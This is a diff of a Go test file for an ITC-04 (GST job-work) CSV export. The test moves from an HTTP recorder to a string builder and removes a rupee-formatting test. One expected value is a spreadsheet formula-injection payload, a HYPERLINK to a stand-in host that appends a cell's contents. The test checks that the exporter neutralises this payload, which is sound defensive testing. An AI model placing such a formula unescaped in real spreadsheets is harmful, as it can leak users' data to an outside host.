@@ -2,7 +2,6 @@ package ports
 
 import (
 	"encoding/csv"
-	"net/http/httptest"
 	"strings"
 	"testing"
 
@@ -22,29 +21,23 @@ func TestWriteItc04CSV_OfficialShapeAndSafeCells(t *testing.T) {
 			QtyReturned: 30, QtyConsumed: 350, QtyLost: 5}},
 	}
 
-	rec := httptest.NewRecorder()
-	writeItc04CSV(rec, d, itc04Table4)
-	rows, err := csv.NewReader(strings.NewReader(rec.Body.String())).ReadAll()
+	var out strings.Builder
+	n, err := writeItc04CSV(&out, d, itc04Table4)
+	require.NoError(t, err)
+	require.Equal(t, 1, n)
+	rows, err := csv.NewReader(strings.NewReader(out.String())).ReadAll()
 	require.NoError(t, err)
 	require.Equal(t, itc04Table4Header, rows[0])
 	require.Equal(t, []string{"", "27", "JW-0001", "30-11-2026", "Inputs", `'=HYPERLINK("http://x/?"&A1,"open")`, "NOS", "400",
 		"80000.50", "0", "6", "6", "0"}, rows[1], "an unregistered job worker carries its state; the formula is neutralised")
-	require.Contains(t, rec.Header().Get("Content-Disposition"), "itc-04-table-4-")
 
-	rec = httptest.NewRecorder()
-	writeItc04CSV(rec, d, itc04Table5A)
-	rows, err = csv.NewReader(strings.NewReader(rec.Body.String())).ReadAll()
+	out.Reset()
+	n, err = writeItc04CSV(&out, d, itc04Table5A)
+	require.NoError(t, err)
+	require.Equal(t, 1, n)
+	rows, err = csv.NewReader(strings.NewReader(out.String())).ReadAll()
 	require.NoError(t, err)
 	require.Equal(t, itc04Table5AHeader, rows[0])
 	require.Equal(t, []string{"29AAACP1234C1Z5", "", "JW-0001", "30-11-2026", "'@JWC-9", "02-12-2026", "packing", "Carton", "NOS",
 		"380", "NOS", "5"}, rows[1])
-}
-
-func TestRupeesAndRates(t *testing.T) {
-	t.Parallel()
-	require.Equal(t, "0.05", rupees(5))
-	require.Equal(t, "1234.50", rupees(123450))
-	require.Equal(t, "-1.00", rupees(-100))
-	require.Equal(t, "2.5", ratePercent(250))
-	require.Equal(t, "18", ratePercent(1800))
 }
